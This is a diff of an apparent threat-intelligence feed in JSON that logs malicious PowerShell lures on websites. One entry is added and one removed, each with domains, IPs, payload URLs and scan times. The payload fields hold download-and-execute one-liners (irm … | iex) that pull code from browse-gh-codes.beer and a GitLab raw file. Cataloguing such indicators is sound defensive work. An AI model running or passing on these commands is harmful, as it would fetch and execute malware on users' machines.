@@ -1,5 +1,29 @@
 [
   {
+    "UrlDomain": "situsjudibolaresmis.com",
+    "DeliveryUrl": [
+      "browse-gh-codes.beer"
+    ],
+    "PayloadUrl": [
+      "https://browse-gh-codes.beer/812acd0fcc689972"
+    ],
+    "IP": [
+      "188.114.96.0"
+    ],
+    "Related": [
+      {
+        "Value": "https://browse-gh-codes.beer/api.php?s=6d61d3c4f0ecf193c89fbb37ccc86999b416c0289e00584d&amp;_v=29936482",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm 'browse-gh-codes.beer/812acd0fcc689972'|iex;",
+    "ResolvedDownloadUrl": [
+      "https://browse-gh-codes.beer/812acd0fcc689972"
+    ],
+    "ReportId": "cmx5olom209ym0oml58cxaomx",
+    "ScannedAt": "2026-12-02T05:24:40.356000+00:00"
+  },
+  {
     "UrlDomain": "lovefoundation.org",
     "DeliveryUrl": [],
     "PayloadUrl": [
@@ -12977,25 +13001,5 @@
     ],
     "ReportId": "cmwrfvujw2j350omlr7lq12wu",
     "ScannedAt": "2026-11-22T06:11:51.571000+00:00"
-  },
-  {
-    "UrlDomain": "folmars.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "107.180.113.70"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/joon1286/1fdbd074-392d-4285-b67e-ff498ddcb29e/-/raw/main/b04f13f7-5981-4267-afc4-1e6152d7b677 | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/joon1286/1fdbd074-392d-4285-b67e-ff498ddcb29e/-/raw/main/b04f13f7-5981-4267-afc4-1e6152d7b677"
-    ],
-    "ReportId": "cmwrdyff62irs0omlxjwupgay",
-    "ScannedAt": "2026-11-22T05:17:52.705000+00:00"
   }
 ]
